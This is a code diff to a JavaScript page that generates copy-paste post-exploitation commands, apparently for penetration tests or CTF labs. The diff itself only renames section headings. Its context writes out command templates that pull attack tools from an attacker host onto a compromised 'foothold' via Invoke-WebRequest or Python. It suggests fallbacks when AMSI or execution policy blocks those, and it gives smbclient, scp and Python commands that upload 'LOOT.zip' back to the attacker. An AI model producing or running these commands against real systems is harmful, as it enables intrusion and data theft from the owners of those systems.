@@ -264,7 +264,7 @@
 
     // 2. Download (target pulls)
     if (!active.length) {
-      html += `<section class="step"><h2>2. Download tools</h2><p class="empty">No ${esc(os)} tools included — tick some Incl. boxes above.</p></section>`;
+      html += `<section class="step"><h2>2. Download tools to ${esc(tgt)} target</h2><p class="empty">No ${esc(os)} tools included — tick some Incl. boxes above.</p></section>`;
     } else {
       const lines = active.map((t) => win
         ? `Invoke-WebRequest -Uri "${url(t.n)}" -OutFile "${path(t.n)}"`
@@ -280,7 +280,7 @@
       ].join("\n")).join("\n");
       const nixFallback = active.map((t) =>
         `python3 -c "import urllib.request as u;u.urlretrieve('${url(t.n)}','${path(t.n)}')"  # ${t.n}`).join("\n");
-      html += `<section class="step"><h2>2. Download tools to target (${esc(os)})</h2>${copyBtn(body)}<pre class="cmd">${esc(body)}</pre>
+      html += `<section class="step"><h2>2. Download tools to ${esc(label)} (${esc(os)}) — ${esc(tgt)}</h2>${copyBtn(body)}<pre class="cmd">${esc(body)}</pre>
         <p class="hint">${win ? "PowerShell: <code>IEX</code>/<code>Invoke-WebRequest</code>." : "Linux: <code>curl</code> + chmod."} Run in the shell on the foothold.</p>
         ${win ? `<div class="warn">If <code>Invoke-WebRequest</code> is blocked by AMSI/exec policy, use these per-tool fallbacks instead:<pre class="cmd">${esc(winFallback)}</pre></div>`
               : `<div class="warn">No <code>curl</code>? Per-tool fallbacks:<pre class="cmd">${esc(nixFallback)}</pre></div>`}
@@ -299,7 +299,7 @@ python3 -c "import urllib.request;urllib.request.urlopen(urllib.request.Request(
 smbclient //${atk}/share -U guest -c 'put ${esc(nixPath(dir,"LOOT.zip"))} LOOT.zip'
 # or scp if SSH is open on the foothold
 scp ${esc(nixPath(dir,"LOOT.zip"))} kali@${atk}:/tmp/`;
-    html += `<section class="step"><h2>3. Upload loot back to attacker</h2>${copyBtn(upBody)}<pre class="cmd">${esc(upBody)}</pre>
+    html += `<section class="step"><h2>3. Upload loot from ${esc(label)} back to attacker</h2>${copyBtn(upBody)}<pre class="cmd">${esc(upBody)}</pre>
       <p class="hint">Receiver on ${esc(atk)}: SMB via <code>impacket-smbserver share . -smb2support -port ${esc(smbPort)}</code>. SSH: run sshd and scp from the target. Swap LOOT.zip for your file.</p></section>`;
 
     // 4. SSH push/pull (attacker side) when ssh to foothold exists
@@ -307,7 +307,7 @@ scp ${esc(nixPath(dir,"LOOT.zip"))} kali@${atk}:/tmp/`;
 scp kali@${tgt}:/remote/path/file.${win ? "exe" : "sh"} .`;
     const sshPush = `# from attacker: push a file ONTO the foothold via SSH
 scp ./local_file kali@${tgt}:${win ? "C:\\\\Windows\\\\Temp\\\\" : "/tmp/"}`;
-    html += `<section class="step"><h2>4. SSH to foothold (if port 22 open, with creds)</h2>${copyBtn(sshPull + "\n" + sshPush)}<pre class="cmd">${esc(sshPull + "\n" + sshPush)}</pre>
+    html += `<section class="step"><h2>4. SSH to ${esc(label)} (if port 22 open, with creds)</h2>${copyBtn(sshPull + "\n" + sshPush)}<pre class="cmd">${esc(sshPull + "\n" + sshPush)}</pre>
       <p class="hint">Use when you have SSH creds into ${esc(tgt)}; avoids needing the target to fetch.</p></section>`;
 
     $("output").innerHTML = banner + html;
